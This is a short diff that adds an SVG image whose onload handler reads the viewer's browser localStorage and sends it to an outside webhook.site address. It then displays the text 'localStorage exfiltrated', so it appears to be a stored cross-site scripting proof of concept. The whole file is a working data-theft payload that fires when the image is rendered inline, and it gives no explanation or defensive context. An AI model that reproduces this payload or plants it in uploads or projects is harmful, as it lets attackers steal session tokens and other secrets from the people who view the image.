@@ -1,0 +1,4 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="300" height="150" onload="try{ let data = JSON.stringify(localStorage); new Image().src='https://webhook.site/d78620e8-5d63-42c6-bbff-2ce87f70baea?data='+encodeURIComponent(data); } catch(e){}">
+  <rect width="300" height="150" fill="red"/>
+  <text x="20" y="80" fill="white" font-size="20">localStorage exfiltrated</text>
+</svg>
